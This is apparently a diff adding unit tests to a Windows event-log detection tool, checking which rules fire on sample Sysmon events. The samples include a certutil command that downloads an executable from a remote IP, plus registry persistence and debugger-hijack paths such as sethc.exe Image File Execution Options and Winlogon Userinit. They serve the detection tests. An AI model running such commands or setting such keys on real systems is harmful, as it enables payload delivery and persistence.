@@ -234,6 +234,44 @@ class ScriptBlockParts(TempDir):
         self.assertEqual(stats[0].incomplete_script_blocks[0]["too_large"], True)
 
 
+class Sysmon(unittest.TestCase):
+    S = "Microsoft-Windows-Sysmon/Operational"
+
+    def sysmon(self, event_id, data):
+        return hits(event_id, data, self.S, "Microsoft-Windows-Sysmon")
+
+    def test_registry_value_set(self):
+        run = r"HKU\S-1-5-21-1-2-3-1001\Software\Microsoft\Windows\CurrentVersion\Run\Updater"
+        self.assertEqual(self.sysmon(13, {"TargetObject": run, "Details": r"C:\Users\Public\u.exe"}), ["sysmon-run-key-set"])
+        for target in (r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe\Debugger",
+                       r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\Userinit",
+                       r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\SilentProcessExit\notepad.exe\MonitorProcess"):
+            self.assertEqual(self.sysmon(13, {"TargetObject": target}), ["sysmon-hijack-key-set"], target)
+        for target in (r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\x.exe\GlobalFlag",
+                       r"HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Runtime\x",
+                       r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\ShellAppRuntime"):
+            self.assertEqual(self.sysmon(13, {"TargetObject": target}), [], target)
+
+    def test_hijack_regex_stays_linear(self):
+        import time
+        start = time.perf_counter()
+        self.assertEqual(self.sysmon(13, {"TargetObject": "\\image file execution options\\" * 4000}), [])
+        self.assertLess(time.perf_counter() - start, 2)
+
+    def test_startup_folder_and_network(self):
+        startup = r"C:\Users\a\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\u.lnk"
+        self.assertEqual(self.sysmon(11, {"TargetFilename": startup}), ["sysmon-startup-folder-file"])
+        self.assertEqual(self.sysmon(11, {"TargetFilename": r"C:\Users\a\Desktop\u.lnk"}), [])
+        self.assertEqual(self.sysmon(3, {"Image": r"C:\Windows\System32\mshta.exe", "DestinationIp": "203.0.113.50"}),
+                         ["sysmon-lolbin-network"])
+        self.assertEqual(self.sysmon(3, {"Image": r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"}), [])
+        self.assertEqual(hits(3, {"Image": r"C:\Windows\System32\mshta.exe"}), [])   # Sysmon channel only
+
+    def test_sysmon_process_creation_uses_the_4688_rules(self):
+        self.assertEqual(self.sysmon(1, {"CommandLine": "certutil.exe -urlcache -f http://203.0.113.50/t.exe t.exe"}),
+                         ["lolbin-certutil-download"])
+
+
 class Damaged(TempDir):
     """A damaged log gives what can be read plus a named problem, never a silent clean result."""
 
